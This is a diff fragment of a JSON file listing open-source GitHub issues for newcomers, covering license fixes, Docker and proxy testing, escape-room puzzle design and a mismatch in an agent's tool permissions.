-      "body_excerpt": "## Summary\nThe repository license is GPL-3.0 (`LICENSE` is GPLv3 and GitHub metadata reports GPL-3.0), but README still presents the project as MIT in places. Update README license references/badge/text so they match the actual license.\n\n## Why\nThis avoids confusing contributors/users and keeps proj"
+      "comments": 0,
+      "body_excerpt": "**No Python needed.** This one suits someone who knows a profession other than software, sales or product.\n\nThe prompts are tested with made-up people, each applying for a made-up job. There are three: a backend engineer, an account executive and a product manager. jobfarming is for any profession, "
+    },
+    {
+      "title": "HTML numeric entities such as &#39; are copied verbatim",
+      "url": "https://github.com/DiegoCraft26/blood-bindgen/issues/632",
+      "repo": "DiegoCraft26/blood-bindgen",
+      "labels": [
+        "bug",
+        "help wanted",
+        "good first issue"
+      ],
+      "comments": 0,
+      "body_excerpt": "```python\ndoxygen.translated([\n    'It&#39;s &#x22;open&#x22;.',\n])\n# gives\n# 'It&#39;s &#x22;open&#x22;.'\n```\n\nOnly the printable ASCII ones, in decimal or in hexadecimal. `&#60;` and `&#62;` must stay as they are: Markdown would read a tag.\n\n### Where\n`src/blood_bindgen/doxygen.py`, near `entities"
+    },
+    {
+      "title": "Docker Desktop: flag a VM memory limit far above what containers use",
+      "url": "https://github.com/Jaffar17/mac-tidy/issues/23",
+      "repo": "Jaffar17/mac-tidy",
+      "labels": [
+        "enhancement",
+        "help wanted",
+        "priority: low"
+      ],
+      "comments": 0,
+      "body_excerpt": "## Problem\n\nDocker Desktop's VM keeps the memory it was given even after containers stop, so lowering its limit in Settings > Resources can free more than any cleanup. mac-tidy doesn't look at that limit. Today it only:\n\n- flags \"virtual machines\" with their real memory use when memory is tight;\n- f"
+    },
+    {
+      "title": "perf(web): draw only the visible rows of the competitor matrix",
+      "url": "https://github.com/AsoBeast/asobeast/issues/1439",
+      "repo": "AsoBeast/asobeast",
+      "labels": [
+        "enhancement",
+        "help wanted"
+      ],
+      "comments": 0,
+      "body_excerpt": "One step of #1144 (finding 5). This one is reserved for @coolswood, whose #1371 already works on it. GitHub only lets me assign you after you comment here, so please comment `/take`, then put `Closes #1439` in the description of #1371.\n\n## Problem\n\nOn the Competitors page, \"Your position against eve"
+    },
+    {
+      "title": "Add a guide to the puzzles and their order in the first three rooms",
+      "url": "https://github.com/hannahro15/classical-music-themed-escape-room/issues/488",
+      "repo": "hannahro15/classical-music-themed-escape-room",
+      "labels": [
+        "documentation",
+        "help wanted",
+        "good first issue",
+        "should-have",
+        "MVP1"
+      ],
+      "comments": 0,
+      "body_excerpt": "## Description\n\nThe first three rooms now have a full puzzle design, but it's spread over many issues. A short guide in the repo would show contributors how each room's puzzles link together, so they can see where their puzzle fits before they start.\n\nAgreed 2027-01-01: add `PUZZLES.md` for **The Pr"
+    },
+    {
+      "title": "A proxy from System Settings",
+      "url": "https://github.com/bervinov/geckon/issues/6",
+      "repo": "bervinov/geckon",
+      "labels": [
+        "help wanted"
+      ],
+      "comments": 0,
+      "body_excerpt": "geckon can read the proxy, its exceptions and a PAC file from System Settings. Only our unit tests have checked this, not a real office network. If you work behind a proxy, please tell us whether `docker pull` works, and what happens when you change the network while geckon is running. Details: [doc"
+    },
+    {
+      "title": "Try geckon with DDEV, Supabase CLI or Testcontainers",
+      "url": "https://github.com/bervinov/geckon/issues/4",
+      "repo": "bervinov/geckon",
+      "labels": [
+        "help wanted"
+      ],
+      "comments": 0,
+      "body_excerpt": "These tools find Docker in their own ways, and we have not run any of them with geckon yet.\n\nWhat to do: take one of them, start a project, leave it alone for 15 minutes and use it again.\n\nWhat we would like to know: did it find Docker by itself after `geckon use`, did everything start, did the proj"
+    },
+    {
+      "title": "Show the result in the changed files when the comment is not allowed",
+      "url": "https://github.com/coherera/schema-breakcheck/issues/29",
+      "repo": "coherera/schema-breakcheck",
+      "labels": [
+        "help wanted"
+      ],
+      "comments": 0,
+      "body_excerpt": "A pull request from a fork has a read-only token, so the Action cannot comment there. The result is in the job summary, one click further than most reviewers go.\n\n**What we would like:** the Action also reports each breaking change as a [workflow command](https://docs.github.com/en/actions/reference"
+    },
+    {
+      "title": "Open a project from a real phone",
+      "url": "https://github.com/bervinov/geckon/issues/3",
+      "repo": "bervinov/geckon",
+      "labels": [
+        "help wanted",
+        "good first issue"
+      ],
+      "comments": 0,
+      "body_excerpt": "With `lan=on` in `~/.geckon/config` the ports of your projects can be opened from other devices in the same network. So far we have tried this only from the same Mac.\n\nWhat to do: turn it on, restart geckon with `geckon stop && geckon start`, and open the address that `geckon status` shows after `la"
+    },
+    {
+      "title": "Show what the check would have said about your last commits",
+      "url": "https://github.com/coherera/schema-breakcheck/issues/28",
+      "repo": "coherera/schema-breakcheck",
+      "labels": [
+        "help wanted"
+      ],
+      "comments": 0,
+      "body_excerpt": "The first run of the tool is usually on a clean branch, and it says that nothing changed. That proves little.\n\n**What we would like:** `schema-breakcheck history` goes through the last commits that touched a schema and prints what the check would have said for each, with a total at the end. Then you"
+    },
+    {
+      "title": "Open a project over https in Safari, Chrome and Firefox",
+      "url": "https://github.com/bervinov/geckon/issues/2",
+      "repo": "bervinov/geckon",
+      "labels": [
+        "help wanted",
+        "good first issue"
+      ],
+      "comments": 0,
+      "body_excerpt": "`geckon https on` creates a certificate authority on your Mac and asks macOS to trust it. We have checked it with the certificate check of macOS, `curl`, OpenSSL and Node, but nobody has opened such an address in a browser yet.\n\nWhat to do: run `geckon https on`, open `https://NAME.localhost` of any"
+    },
+    {
+      "title": "Composer's Study room puzzle 5: Put the jigsaw together and open the exit door",
+      "url": "https://github.com/hannahro15/classical-music-themed-escape-room/issues/487",
+      "repo": "hannahro15/classical-music-themed-escape-room",
+      "labels": [
+        "enhancement",
+        "help wanted",
+        "must-have",
+        "MVP2",
+        "gameplay"
+      ],
+      "comments": 0,
+      "body_excerpt": "## Description\n\nThe last step of the Composer's Study's chain (#62). The four jigsaw pieces from #483, #484, #485 and #486 go on a puzzle board, like the Practice Room's (#280). The finished picture is the end of the composer's **finished score**. Its last four notes are **F A D E**: the music ends "
+    },
+    {
+      "title": "Composer's Study room puzzle 4: Put the dynamics in order from quiet to loud",
+      "url": "https://github.com/hannahro15/classical-music-themed-escape-room/issues/486",
+      "repo": "hannahro15/classical-music-themed-escape-room",
+      "labels": [
+        "enhancement",
+        "help wanted",
+        "must-have",
+        "MVP2",
+        "gameplay"
+      ],
+      "comments": 0,
+      "body_excerpt": "## Description\n\nStep 4 of the Composer's Study's chain (#62). Agreed 2027-01-01: each puzzle gives what the next one needs, plus one jigsaw piece.\n\nThe audio gear is silent because a cable is missing. Using the **audio cable** from #485 on it (#310) switches it on. Five faders are then labelled with"
+    },
+    {
+      "title": "Composer's Study room puzzle 3: Finish the last bar of three melodies",
+      "url": "https://github.com/hannahro15/classical-music-themed-escape-room/issues/485",
+      "repo": "hannahro15/classical-music-themed-escape-room",
+      "labels": [
+        "enhancement",
+        "help wanted",
+        "must-have",
+        "MVP2",
+        "gameplay"
+      ],
+      "comments": 0,
+      "body_excerpt": "## Description\n\nStep 3 of the Composer's Study's chain (#62). Agreed 2027-01-01: each puzzle gives what the next one needs, plus one jigsaw piece.\n\nThe three short melodies from #484 each have their **last note missing**. Each should end on its home note, the one its key is named after. The key sign"
+    },
+    {
+      "title": "Composer's Study room puzzle 2: Play the piano roll on the desk keyboard",
+      "url": "https://github.com/hannahro15/classical-music-themed-escape-room/issues/484",
+      "repo": "hannahro15/classical-music-themed-escape-room",
+      "labels": [
+        "enhancement",
+        "help wanted",
+        "must-have",
+        "MVP2",
+        "gameplay"
+      ],
+      "comments": 0,
+      "body_excerpt": "## Description\n\nStep 2 of the Composer's Study's chain (#62). Agreed 2027-01-01: each puzzle gives what the next one needs, plus one jigsaw piece.\n\nThe screens unlocked in #483 show a **piano roll**, the way music software draws notes: coloured blocks running from left to right beside a sideways pia"
     },
     {
       "title": "[S4][coherence] The explore agent is told it can't run commands, but it has the shell tool",
@@ -2693,7 +2656,7 @@
         "bug",
         "good first issue"
       ],
-      "comments": 0,
+      "comments": 1,
       "body_excerpt": "### What happens\n\n`agents/builtin/explore.md` lists `shell` in `allowed_tools`. Further down, under \"Read-only, by construction\", it says:\n\n> You cannot write, edit or run anything that changes state — those tools are not in your set.\n\n### Why it's wrong / Severity\n\n`S4`. The shell can change things"
     },
     {
@@ -2767,7 +2730,7 @@
         "enhancement",
         "good first issue"
       ],
-      "comments": 28,
+      "comments": 29,
       "body_excerpt": "## 📋 Project Organization & Tracking\n\n### Overview\nThis issue serves as a **central tracking point** for all project organization, documentation, and community building efforts.\n\n---\n\n## 🎯 Goals\n\n1. **Improve Documentation**\n   - [x] Create CONTRIBUTING.md (PR #165)\n   - [x] Create ROADMAP.md (PR #1"
     },
     {
@@ -2796,6 +2759,18 @@
       ],
       "comments": 0,
       "body_excerpt": "### Descriprion\n\nCurrently, it's the owner logo that is displayed, but we want the project image instead.\nWe can get it in looking for the first image present in the readme. \n\n### Preview\n\n<img width=\"1183\" height=\"627\" alt=\"Image\" src=\"https://github.com/user-attachments/assets/603fc44c-315a-4bea-8"
+    },
+    {
+      "title": "corpus-repair: testdir:typeparam/issue47272.go — command exceeded time limit",
+      "url": "https://github.com/bashsharp/bashsharp-tests/issues/500",
+      "repo": "bashsharp/bashsharp-tests",
+      "labels": [
+        "good first issue",
+        "corpus-repair",
+        "group:G2-interpreter-speed"
+      ],
+      "comments": 0,
+      "body_excerpt": "**Root:** `testdir:typeparam/issue47272.go` (runner `testdir`, failing mode(s): interpreted)\n**Group:** `G2-interpreter-speed` — see [go-corpus-state-2026-09-24](https://github.com/bashsharp/bashsharp/blob/main/docs/go-corpus-state-2026-09-24.md). **Newly failing since 2026-09-17.**\n**First line of "
     }
   ]
 }
